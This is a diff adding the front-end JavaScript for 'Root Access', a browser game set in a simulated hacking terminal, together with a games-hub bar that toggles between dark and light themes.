+const $=s=>document.querySelector(s),esc=s=>String(s).replace(/[&<>"]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]));
+let S;try{S=RA.fix(JSON.parse(localStorage.getItem(RA.KEY)))}catch(e){S=RA.newSave()}
+const save=()=>{try{localStorage.setItem(RA.KEY,JSON.stringify(S))}catch(e){}};
+let G=null,LI=0,scr='menu',paused=false,bi=0,hp=-1,draft='',last=0,shown=false,gprev=[];
+const RM=matchMedia('(prefers-reduced-motion: reduce)');
+const tout=$('#tout'),tin=$('#tin'),term=$('#term'),feed=$('#feed');
+
+/* ---------- screens ---------- */
+function go(id){scr=id;$('#s-menu').hidden=id!=='menu';$('#s-play').hidden=id!=='play';$('#b-levels').hidden=id!=='play';if(id==='menu'){$('#ov').hidden=true;drawMenu()}hdr()}
+function hdr(){$('#h-stars').textContent=`★ ${RA.totalStars(S)} / ${RA.LEVELS.length*3}`}
+function drawMenu(){$('#lvls').innerHTML=RA.LEVELS.map((L,i)=>{const st=RA.starsOf(S,L),ok=RA.unlocked(S,i),r=S.lv[L.id];
+ return `<button class="lv" data-lv="${i}" ${ok?'':'disabled'} aria-label="Level ${i+1}: ${esc(L.n)}${ok?`, ${st} of 3 stars`:', locked'}"><span class="no">LEVEL ${String(i+1).padStart(2,'0')} · ${esc(L.host)}</span><span class="nm">${esc(L.n)}</span><span class="tg">${esc(L.tag)}</span>
+  <span class="st">${ok?'★'.repeat(st)+'<i>'+'★'.repeat(3-st)+'</i>'+(r&&r.t?` <span class="dim" style="letter-spacing:0;font-size:12px">best ${RA.fmtT(r.t)}</span>`:''):'<span class="dim">locked</span>'}</span></button>`}).join('')}
+$('#lvls').addEventListener('click',e=>{const b=e.target.closest('[data-lv]');if(b&&!b.disabled)openLevel(+b.dataset.lv)});
+$('#b-levels').onclick=()=>{leave();go('menu')};
+function leave(){if(G&&!G.done&&G.cmds){S.stats.cmds+=G.cmds;S.stats.hints+=G.hints;save()}G=null}
+
+function openLevel(i){LI=i;G=RA.newGame(i,(Math.random()*2147483647)|0);bi=0;hp=-1;draft='';paused=false;shown=false;gprev=G.gok.slice();
+ tout.innerHTML='';feed.innerHTML='';$('#ov').hidden=true;$('#pz').hidden=true;status('');
+ const L=G.L;$('#m-no').textContent=`LEVEL ${i+1} · ${L.host} · ${L.tag}`;$('#m-name').textContent=L.n;$('#m-story').textContent=L.story;$('#f-host').textContent=L.host;
+ $('#m-meter').hidden=!L.meter;
+ print([{s:`Root Access · level ${i+1}: ${L.n}`,c:'ok'},{s:`Connected to ${L.host} as ${L.user}. Everything here is simulated.`,c:'dim'},{s:'Type help for commands, man CMD for details, hint if stuck (costs a star).',c:'dim'},'']);
+ S.stats.played++;save();go('play');goals();promptUpd();hud();tin.focus();setTimeout(()=>tin.focus(),30)}
+
+/* ---------- terminal ---------- */
+function lineEl(l){const d=document.createElement('div');if(typeof l==='string')d.textContent=l;else if(l.seg)d.innerHTML=l.seg.map(([t,c])=>c?`<span class="t-${c}">${esc(t)}</span>`:esc(t)).join('');else{d.textContent=l.s;if(l.c)d.className='t-'+l.c}return d}
+function print(ls){const f=document.createDocumentFragment();for(const l of ls)f.appendChild(lineEl(l));tout.appendChild(f);while(tout.childNodes.length>600)tout.removeChild(tout.firstChild);term.scrollTop=term.scrollHeight}
+const echoLine=v=>({seg:[[RA.prompt(G),'pr'],[v,'']]});
+function promptUpd(){$('#prompt').textContent=RA.prompt(G)}
+function submitLine(){if(!G)return;const v=tin.value;tin.value='';hp=-1;draft='';print([echoLine(v)]);if(paused)setPause(false);
+ const r=RA.run(G,v);if(r.act==='clear')tout.innerHTML='';else print(r.lines);
+ if(r.act==='exit'){print([{s:'logout',c:'dim'}]);setTimeout(()=>{leave();go('menu')},400);return}
+ promptUpd();flush();goals();hud();term.scrollTop=term.scrollHeight}
+function doComplete(){const r=RA.complete(G,tin.value);tin.value=r.line;if(r.opts.length)print([echoLine(r.line),r.opts.join('  ')])}
+function histMove(d){const H=G.hist;if(!H.length)return;if(hp===-1){if(d>0)return;draft=tin.value;hp=H.length}hp=Math.max(0,Math.min(H.length,hp+d));
+ tin.value=hp===H.length?draft:H[hp];if(hp===H.length)hp=-1;const n=tin.value.length;setTimeout(()=>tin.setSelectionRange(n,n),0)}
+tin.addEventListener('keydown',e=>{e.stopPropagation();if(!G)return;RA.touch(G);
+ if(e.key==='Enter'){e.preventDefault();submitLine()}
+ else if(e.key==='Tab'){e.preventDefault();doComplete()}
+ else if(e.key==='ArrowUp'){e.preventDefault();histMove(-1)}else if(e.key==='ArrowDown'){e.preventDefault();histMove(1)}
+ else if(e.key==='Escape'){e.preventDefault();setPause(!paused)}
+ else if(e.ctrlKey&&(e.key==='l'||e.key==='L')){e.preventDefault();tout.innerHTML=''}
+ else if(e.ctrlKey&&(e.key==='c'||e.key==='C')&&!String(getSelection()).length){e.preventDefault();print([echoLine(tin.value+'^C')]);tin.value='';hp=-1}
+ else if(paused&&e.key.length===1)setPause(false)});
+term.addEventListener('mouseup',()=>{if(!String(getSelection()).length)tin.focus()});
+$('#keys').addEventListener('click',e=>{const b=e.target.closest('[data-k]');if(!b||!G)return;const k=b.dataset.k;RA.touch(G);
+ if(k==='pause'){setPause(!paused);return}
+ if(k==='tab')doComplete();else if(k==='up')histMove(-1);else if(k==='down')histMove(1);else if(k==='clear')tout.innerHTML='';else{tin.value=k;submitLine()}
+ tin.focus()});
+
+/* ---------- side panel ---------- */
+function goals(){if(!G)return;$('#m-goals').innerHTML=G.L.goals.map((g,i)=>`<li class="${G.gok[i]?'ok':''}${G.gok[i]&&!gprev[i]&&!RM.matches?' pop':''}"><i>${G.gok[i]?'✓':'○'}</i><span>${esc(g.t)}</span></li>`).join('');gprev=G.gok.slice()}
+function status(m){$('#status').textContent=m}
+const LOUD=['goal','undo','win','fail','meter','found','nudge','respawn'];
+function flush(){if(!G)return;const B=G.beats;if(bi>=B.length)return;const f=document.createDocumentFragment();let say='',glow='';
+ for(;bi<B.length;bi++){const b=B[bi];const d=document.createElement('div');d.className='fl k-'+b.k;d.innerHTML=`<time>${b.ts}</time>${esc(b.s)}`;f.appendChild(d);
+  if(LOUD.includes(b.k)){say=b.s;glow=b.k}}
+ feed.appendChild(f);while(feed.childNodes.length>120)feed.removeChild(feed.firstChild);feed.scrollTop=feed.scrollHeight;
+ if(say)status(say);if(!glow)return;goals();
+ if(RM.matches)return;const el=glow==='goal'||glow==='win'?$('.mission'):glow==='fail'?term:glow==='meter'||glow==='respawn'||glow==='undo'?$('#m-meter').hidden?$('.mission'):$('#m-meter'):$('.feedbox');
+ const c=glow==='goal'||glow==='win'?'glow':glow==='fail'?'shake':'alarm';el.classList.remove('glow','shake','alarm');void el.offsetWidth;el.classList.add(c)}
+function hud(){if(!G)return;const L=G.L;const t=$('#u-t'),c=$('#u-c');t.textContent=RA.fmtT(Math.floor(G.t));t.className=G.t>L.par[0]?'over':'';$('#u-tp').textContent='par '+RA.fmtT(L.par[0]);
+ c.textContent=G.cmds;c.className=G.cmds>L.par[1]?'over':'';$('#u-cp').textContent='par '+L.par[1];$('#u-h').textContent=G.hints;
+ if(L.meter){$('#mt-n').textContent=L.meter.n;$('#mt-v').textContent=RA.meterLabel(G)+(G.mstop?' · halted':'');const b=$('#mt-bar');b.querySelector('i').style.width=G.meter.toFixed(1)+'%';b.className='bar'+(G.mstop?' calm':G.meter>=75?' hot':'')}}
+function setPause(p){if(!G||G.done)p=false;paused=p;$('#pz').hidden=!p;status(p?'Paused. Press Esc or P to resume.':'');if(!p)tin.focus();else $('#b-resume').focus()}
+$('#b-resume').onclick=()=>setPause(false);
+document.addEventListener('visibilitychange',()=>{if(document.hidden&&scr==='play'&&G&&!G.done)setPause(true)});
+
+/* ---------- result ---------- */
+function results(){const L=G.L,rec=S.lv[L.id]||(S.lv[L.id]={st:0,t:0,c:0}),win=G.win,r=G.res||{stars:[false,false,false],n:0};
+ if(win){if(r.n>rec.st)rec.st=r.n;if(!rec.t||G.t<rec.t)rec.t=Math.max(1,Math.round(G.t));if(!rec.c||G.cmds<rec.c)rec.c=G.cmds;S.stats.solved++}else S.stats.fails++;
+ S.stats.cmds+=G.cmds;S.stats.hints+=G.hints;S.stats.stars=RA.totalStars(S);S.stats.cleared=RA.LEVELS.filter(x=>RA.starsOf(S,x)>0).length;save();hdr();
+ const next=LI+1<RA.LEVELS.length&&RA.unlocked(S,LI+1);const lab=['Machine secured','No hint command used',`Par: ${RA.fmtT(L.par[0])} and ${L.par[1]} commands`];
+ $('#ov').innerHTML=`<div class="card ${win?'':'bad'}" role="dialog" aria-label="Level result"><h3 class="${win?'ac':'rd'}">${win?'Access secured':'Too late'}</h3>
+  <div class="big" aria-label="${r.n} of 3 stars">${'★'.repeat(r.n)}<i>${'★'.repeat(3-r.n)}</i></div>${win?'':`<p class="rd" style="margin:0 0 6px">${esc(G.fail)}</p>`}
+  <dl>${win?lab.map((t,i)=>`<dt>${r.stars[i]?'★':'☆'} ${esc(t)}</dt><dd>${r.stars[i]?'<span class="ac">yes</span>':'<span class="dim">no</span>'}</dd>`).join(''):''}
+  <dt>Time</dt><dd>${RA.fmtT(Math.round(G.t))}</dd><dt>Commands</dt><dd>${G.cmds}</dd><dt>Hints used</dt><dd>${G.hints}</dd><dt>Goals cleared</dt><dd>${G.gok.filter(Boolean).length} / ${G.gok.length}</dd></dl>
+  <p class="lesson"><b class="ac">Real-world lesson:</b> ${esc(L.lesson)}</p>
+  <div class="row"><button class="btn" data-o="retry"><kbd>R</kbd>Retry</button><button class="btn" data-o="menu"><kbd>L</kbd>Levels</button>${win&&next?`<button class="btn pri" data-o="next"><kbd>N</kbd>Next level</button>`:''}</div></div>`;
+ $('#ov').hidden=false;const f=$('#ov [data-o="next"]')||$('#ov [data-o="retry"]');f&&f.focus()}
+function ovAct(o){$('#ov').hidden=true;if(o==='retry')openLevel(LI);else if(o==='next')openLevel(LI+1);else{G=null;go('menu')}}
+$('#ov').addEventListener('click',e=>{const b=e.target.closest('[data-o]');if(b)ovAct(b.dataset.o)});
+addEventListener('keydown',e=>{if(e.ctrlKey||e.metaKey||e.altKey)return;const k=e.key.toLowerCase();
+ if(!$('#ov').hidden){if(k==='r')ovAct('retry');else if(k==='l'||k==='escape')ovAct('menu');else if(k==='n'&&$('#ov [data-o="next"]'))ovAct('next');return}
+ if(scr!=='play'||!G)return;
+ if(k==='escape'||k==='p'){e.preventDefault();setPause(!paused);return}
+ if(e.target.closest&&e.target.closest('button,a'))return;
+ if(e.key.length===1&&!paused){e.preventDefault();tin.focus();tin.value+=e.key;RA.touch(G)}
+ else if(e.key==='Enter'&&!paused){e.preventDefault();tin.focus();submitLine()}});
+
+/* ---------- loop ---------- */
+function frame(now){const dt=Math.min(.25,(now-(last||now))/1000);last=now;
+ if(G&&scr==='play'){if(!paused&&!G.done)RA.tick(G,dt);flush();hud();if(G.done&&!shown){shown=true;promptUpd();setTimeout(()=>{if(G&&G.done)results()},G.win?900:700)}}
+ requestAnimationFrame(frame)}
+addEventListener('beforeunload',save);
+go('menu');requestAnimationFrame(frame);
+})();
+</script>
+<!-- games-bar: added by build-play.py. Back to the games hub, and dark or light mode for this site or all of them -->
+<style>
+#gbar{position:fixed;left:12px;bottom:12px;z-index:2147483000;display:flex;gap:6px;align-items:flex-end;font:600 13px/1.2 "Chakra Petch",ui-sans-serif,system-ui,"Segoe UI",sans-serif;--gb:rgba(10,24,28,.86);--gl:#2c5a5f;--gi:#e8f1f0;--ga:#5fd3c6}
+#gbar.top{left:auto;right:12px;bottom:auto;top:12px;flex-direction:row-reverse;align-items:flex-start}
+#gbar.inline{position:relative;left:auto;bottom:auto;z-index:30;align-items:center}
+#gbar.inline .ask{position:absolute;top:calc(100% + 8px);right:0;width:250px}
+#gbar.inline a,#gbar.inline button{min-height:30px}
+:root[data-mode=light] #gbar{--gb:rgba(255,255,255,.9);--gl:#9fbcbd;--gi:#0c1f22;--ga:#0d7c72}
+#gbar a,#gbar button{display:inline-flex;align-items:center;gap:6px;min-height:36px;padding:0 12px;font:inherit;color:var(--gi);background:var(--gb);border:1px solid var(--gl);text-decoration:none;cursor:pointer;opacity:.8;clip-path:polygon(7px 0,100% 0,100% calc(100% - 7px),calc(100% - 7px) 100%,0 100%,0 7px)}
+#gbar a:hover,#gbar button:hover,#gbar a:focus-visible,#gbar button:focus-visible{opacity:1;border-color:var(--ga);outline:none}
+#gbar a:focus-visible,#gbar button:focus-visible{background:var(--ga);color:var(--gb)}
+#gbar svg{width:15px;height:15px;fill:currentColor}
+#gbar .ask{display:flex;flex-direction:column;gap:8px;padding:10px 12px;background:var(--gb);border:1px solid var(--ga);color:var(--gi);max-width:250px;clip-path:polygon(9px 0,100% 0,100% calc(100% - 9px),calc(100% - 9px) 100%,0 100%,0 9px)}
+#gbar .ask div{display:flex;gap:6px;flex-wrap:wrap}
+#gbar .ask button{opacity:1;min-height:32px}
+#gbar .ask button.pri{background:var(--ga);color:var(--gb);border-color:var(--ga)}
+#gbar [hidden]{display:none!important}
+@media print{#gbar{display:none}}
+</style>
+<div id="gbar">
+ <a id="gb-back" href="../Play.html" title="Back to all games">◂ Games</a>
+ <button id="gb-mode" type="button"></button>
+ <div class="ask" id="gb-ask" role="dialog" aria-label="Keep this theme" hidden>
+  <span id="gb-q"></span>
+  <div><button type="button" class="pri" id="gb-site"></button><button type="button" id="gb-all">All games</button></div>
+ </div>
+</div>
+<script>
+{
+const SITE='rootaccess',NAME='Root Access',HUB='https://claude.ai/artifact/QvGntiXeMGw2R5XCUULwRt',K='games.theme.v1';
+const $=id=>document.getElementById(id),bar=$('gbar'),back=$('gb-back'),btn=$('gb-mode'),ask=$('gb-ask');
+const SUN='<svg viewBox="0 0 16 16" aria-hidden="true"><circle cx="8" cy="8" r="3.2"/><path d="M7.3 0h1.4v2.6H7.3zM7.3 13.4h1.4V16H7.3zM0 7.3h2.6v1.4H0zM13.4 7.3H16v1.4h-2.6zM2.1 3.1l1-1 1.8 1.8-1 1zM11.1 12.1l1-1 1.8 1.8-1 1zM2.1 12.9l1.8-1.8 1 1-1.8 1.8zM11.1 3.9l1.8-1.8 1 1-1.8 1.8z"/></svg>';
+const MOON='<svg viewBox="0 0 16 16" aria-hidden="true"><path d="M10.6 1.2A7 7 0 1 0 14.8 11 5.6 5.6 0 0 1 10.6 1.2z"/></svg>';
+const read=()=>{try{const t=JSON.parse(localStorage.getItem(K))||{};t.site=t.site||{};return t}catch(e){return {site:{}}}};
+const write=t=>{try{localStorage.setItem(K,JSON.stringify(t))}catch(e){}};
+const cur=()=>{const t=read();return t.site[SITE]||t.all||'dark'};
+function show(){const m=cur();document.documentElement.dataset.mode=m;btn.innerHTML=(m==='dark'?SUN:MOON)+(m==='dark'?'Light':'Dark');
+ btn.title='Switch to '+(m==='dark'?'light':'dark')+' mode';btn.setAttribute('aria-label',btn.title);dispatchEvent(new CustomEvent('games-theme',{detail:m}))}
+let hideT=0;
+btn.onclick=()=>{const t=read(),m=cur()==='dark'?'light':'dark';t.site[SITE]=m;write(t);show();// kept for this site until they pick
+ $('gb-q').textContent=`${m==='dark'?'Dark':'Light'} mode on. Keep it for:`;$('gb-site').textContent=NAME+' only';ask.hidden=false;clearTimeout(hideT);hideT=setTimeout(()=>ask.hidden=true,9000)};
+$('gb-site').onclick=()=>{ask.hidden=true};
+$('gb-all').onclick=()=>{const m=cur();write({all:m,site:{}});ask.hidden=true;show()};
+addEventListener('keydown',e=>{if(e.key==='Escape'&&!ask.hidden)ask.hidden=true});
+addEventListener('storage',e=>{if(e.key===K)show()});
+// in the hub the button calls it directly; opened on its own it links to the hub
+let hub=null;try{if(parent!==window&&parent.__gamesHub)hub=parent.__gamesHub}catch(e){}
+const local=location.protocol==='file:'||/^(localhost|127\.0\.0\.1|\[::1\])$/.test(location.hostname);
+// a game can give the bar a place in its own layout with an empty element id="games-bar-slot"
+const slot=document.getElementById('games-bar-slot');if(slot){slot.appendChild(bar);bar.classList.add('inline')}
+if(SITE==='hub'){back.hidden=true;bar.classList.add('top')}
+else if(hub){back.onclick=e=>{e.preventDefault();try{dispatchEvent(new Event('beforeunload'))}catch(_){}hub.home()};
+ // console commands a game lists in window.__console, e.g. ['money'], also work from the hub's console
+ const sh=()=>{if(Array.isArray(window.__console)&&hub.share)hub.share(window.__console,window)};if(document.readyState==='complete')sh();else addEventListener('load',sh)}
+else if(!local){if(HUB)back.href=HUB;else back.hidden=true}
+show();
+}
+</script>
+<!-- /games-bar -->
+</body>
+</html>
